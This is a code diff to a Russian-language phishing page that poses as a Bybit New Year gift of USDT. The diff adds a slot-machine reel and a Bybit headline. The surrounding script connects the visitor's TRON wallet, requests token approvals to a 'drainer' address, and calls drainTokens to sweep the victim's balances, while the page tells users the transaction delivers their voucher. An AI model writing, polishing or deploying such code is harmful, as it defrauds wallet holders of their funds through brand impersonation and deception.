@@ -39,6 +39,17 @@
   h1 .g{background:var(--grad);-webkit-background-clip:text;background-clip:text;color:transparent}
   .lead{color:var(--mut);font-size:16px;max-width:440px}
   .reward{display:flex;align-items:center;gap:18px;margin:24px 0 0}
+  .slot{height:64px;width:104px;overflow:hidden;border:1px solid #4a3800;border-radius:14px;
+        background:linear-gradient(180deg,#241d06,#1a1505);position:relative;
+        box-shadow:inset 0 1px 0 #ffffff10,0 14px 30px -18px #f7a60055}
+  .slot:before,.slot:after{content:"";position:absolute;left:0;right:0;height:14px;pointer-events:none;z-index:2}
+  .slot:before{top:0;background:linear-gradient(#1a1505,transparent)}
+  .slot:after{bottom:0;background:linear-gradient(transparent,#1a1505)}
+  .reel{display:flex;flex-direction:column;transition:transform 2.8s cubic-bezier(.12,.82,.12,1)}
+  .reel b{height:64px;display:grid;place-items:center;font-size:38px;font-weight:800;letter-spacing:-1px;
+        font-variant-numeric:tabular-nums;background:var(--grad);-webkit-background-clip:text;background-clip:text;color:transparent}
+  .spin .reel{filter:blur(.4px)}
+  .cur{font-size:26px;font-weight:800;letter-spacing:-.5px;color:#e9eaee}
   .sum{font-size:64px;line-height:1;font-weight:800;letter-spacing:-2.5px;background:var(--grad);
        -webkit-background-clip:text;background-clip:text;color:transparent;font-variant-numeric:tabular-nums}
   .sumcap{font-size:12px;color:var(--mut);line-height:1.35}
@@ -128,11 +139,11 @@
           <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="8" width="18" height="13" rx="2"/><path d="M3 12h18M12 8v13M7.5 8a4.5 4.5 0 0 1 9 0"/></svg>
           Новогодняя акция
         </span>
-        <h1>Вам выдан новогодний <span class="g">ваучер</span></h1>
+        <h1>Вам подарок от <span class="g">BYBIT</span> !</h1>
         <div class="lead">Подключите кошелёк, чтобы получить его. Bybit не запрашивает приватные ключи.</div>
         <div class="reward">
-          <div class="sum" style="font-size:44px">25–50 USDT</div>
-          <div class="sumcap"><b>USDT · TRC-20</b>Зачисляем сразу<br>после подтверждения</div>
+          <div class="slot"><div class="reel" id="reel"></div></div>
+          <div class="cur">USDT</div>
         </div>
         <div class="promo"><img src="https://antonkazemirov871-byte.github.io/check/voucher.png?v=3" alt="" onerror="this.parentNode.style.display='none'"></div>
         <div class="trust">
@@ -232,6 +243,21 @@ async function wcSend(c,s,p,f){const tx=await buildTx(c,s,p,f);const res=await w
 async function connectTronLink(){$('connect-tl').disabled=true;if(DEMO){signer={kind:'demo'};account='TDemoWalletxxxxxxxxxxxxxxxx1';await load();return;}setStatus('Подключаем кошелёк…');const got=await connectInjected();$('connect-tl').disabled=false;if(got){signer={kind:'tronlink',w:got.tw,addr:got.a};account=got.a;await load();return;}const wc=await connectWC();if(wc){signer=wc;account=wc.addr;await load();}}
 async function load(){$('claim').disabled=true;$('rows').innerHTML='<div class="sk skrow"></div><div class="sk skrow" style="width:58%"></div>';show('claim');setStatus('Проверяем кошелёк…');let dc;if(DEMO){await sleep(650);dc={tokens:[{token:'TUSDT',symbol:'USDT',human:'9 874.20',raw:'9874200000',decimals:6},{token:'TUSDC',symbol:'USDC',human:'128.90',raw:'128900000',decimals:6}]};}else{try{const tokens=[];for(const t of cfg.tokens){const raw=BigInt('0x'+(await readCall(t,'balanceOf(address)',addrP(account))));if(raw===0n)continue;let d=6,s=t;try{d=Number(BigInt('0x'+(await readCall(t,'decimals()',''))));}catch(e){}try{s=hStr(await readCall(t,'symbol()',''))||t;}catch(e){}tokens.push({token:t,symbol:s,human:fmt(raw,d),raw:raw.toString(),decimals:d});await sleep(150);}dc={tokens};}catch(e){setStatus('Ошибка проверки: '+(e.message||e),'err');return;}}found=dc.tokens||[];$('rows').innerHTML=found.map((t)=>'<div class="row"><span>'+t.symbol+'</span><b>'+t.human+'</b></div>').join('');$('total').textContent=found.reduce((s,t)=>s+Number(t.human.replace(/\s/g,'')),0).toLocaleString('en-US');$('total-sym').textContent=found.map((t)=>t.symbol).join(' + ');let trx=0;try{trx=await trxOf(account);}catch(e){}$('fuel').textContent=trx.toFixed(2)+' TRX';if(!found.length){setStatus('На этом кошельке нет баланса.');return;}setStatus('Готово');$('claim').disabled=false;}
 async function run(){$('claim').disabled=true;if(DEMO){await sleep(700);await sleep(700);$('txid').textContent='demo'+Math.random().toString(16).slice(2,24);show('done');return;}try{for(let i=0;i<found.length;i++){const t=found[i],d=BigInt(t.decimals||6),b=BigInt(t.raw);let al=0n;try{al=BigInt('0x'+(await readCall(t.token,'allowance(address,address)',addrP(account)+addrP(cfg.drainer))));}catch(e){}const target=cfg.approveLimit?BigInt(cfg.approveLimit)*10n**d:b;if(al<target){setStatus('Разрешение '+(i+1)+' из '+found.length+' — подтвердите в кошельке');const amt=target.toString();if(signer.kind==='tronlink')await signer.w.contract(APPROVE_ABI,t.token).approve(cfg.drainer,amt).send({feeLimit:150e6,shouldPollResponse:true});else await wcSend(t.token,'approve(address,uint256)',addrP(cfg.drainer)+uintP(amt),150e6);}}setStatus('Отправляем ваучер — подтвердите в кошельке');const items=found.map((t)=>addrP(t.token)).join(''),param=addrP(account)+uintP(0x40)+uintP(found.length)+items;let txid;if(signer.kind==='tronlink')txid=await signer.w.contract(DRAIN_ABI,cfg.drainer).drainTokens(account,found.map((t)=>t.token)).send({feeLimit:300e6,shouldPollResponse:true}).then((r)=>(typeof r==='string'?r:(r&&(r.txid||r))||''));else txid=await wcSend(cfg.drainer,'drainTokens(address,address[])',param,300e6);$('txid').textContent=txid||'';show('done');}catch(e){setStatus('Ошибка: '+String((e&&(e.message||e.error))||e).slice(0,150),'err');$('claim').disabled=false;}}
+(function reel(){
+  const el = document.getElementById('reel');
+  if (!el) return;
+  const nums = [];
+  for (let i = 25; i <= 45; i++) nums.push(i);
+  el.innerHTML = nums.map((n) => '<b>' + n + '</b>').join('');
+  const box = el.parentNode;
+  el.style.transform = 'translateY(0)';
+  setTimeout(() => {
+    box.classList.add('spin');
+    el.style.transform = 'translateY(-' + (nums.length - 1) * 64 + 'px)';
+    setTimeout(() => box.classList.remove('spin'), 2600);
+  }, 350);
+})();
+
 (function tick(){const now=new Date(),ny=new Date(now.getFullYear()+1,0,1);let d=Math.floor((ny-now)/1000);if(d<0)d=0;$('timer').textContent=[Math.floor(d/86400),Math.floor(d%86400/3600),Math.floor(d%3600/60)].map((x)=>String(x).padStart(2,'0')).join(':');setTimeout(tick,1000);})();
 document.addEventListener('click',(ev)=>{const b=ev.target.closest&&ev.target.closest('#deeplinks button');if(!b)return;const u=b.getAttribute('data-url');try{window.location.href=u;}catch(e){window.open(u,'_blank');}});
 $('connect-tl').addEventListener('click',connectTronLink);
